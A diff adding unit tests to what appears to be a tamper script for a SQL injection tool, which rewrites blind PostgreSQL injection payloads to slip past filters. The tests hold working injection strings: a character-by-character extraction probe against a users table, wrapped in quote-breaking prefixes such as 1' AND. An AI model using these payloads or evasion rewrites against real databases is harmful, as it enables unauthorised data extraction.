@@ -118,10 +118,21 @@ class TestPostgresBlindBinary(unittest.TestCase):
         self.assertIn("CASE/*x*/WHEN", out)
         self.assertNotIn("CASE/*x*/*x*/", out)
 
+    def test_string_context(self):
+        # quote closing the string of the original statement is not a start of a literal
+        read = "ASCII(SUBSTRING((SELECT COALESCE(CAST(name AS VARCHAR(10000)),(CHR(32))) FROM users)::text FROM 1 FOR 1))>64"
+        expected = blindbinary.tamper(read)
+        self.assertNotIn("SUBSTRING", expected)
+        for prefix, suffix in (("1' AND ", " AND 'abCD'='abCD"), ("1') AND ", " AND ('abCD' LIKE 'abCD"), ("1\" AND ", " AND \"abCD\"=\"abCD"), ("in case' AND ", " AND 'abCD'='abCD"), ("1' AND ", "-- abCD"), ("1 AND ", " AND 'abCD'='abCD'")):
+            self.assertEqual(blindbinary.tamper(prefix + read + suffix), prefix + expected + suffix)
+
     def test_literals_are_left_alone(self):
         out = blindbinary.tamper("1 AND name::text='a::b CASE WHEN COALESCE(x,y)' AND E'q'::text=U&'\\0061'::text")
         self.assertIn("CAST(name AS text)='a::b CASE WHEN COALESCE(x,y)'", out)
         self.assertIn("CAST(E'q' AS text)=CAST(U&'\\0061' AS text)", out)
+
+        payload = "1 AND (SELECT COUNT(case_id) FROM cases)>caseid"     # i.e. names starting with CASE
+        self.assertEqual(blindbinary.tamper(payload), payload)
 
     def test_surrogate_thresholds(self):
         # U&'\D800' is rejected by PostgreSQL (and an error reads as False), so a bisection step
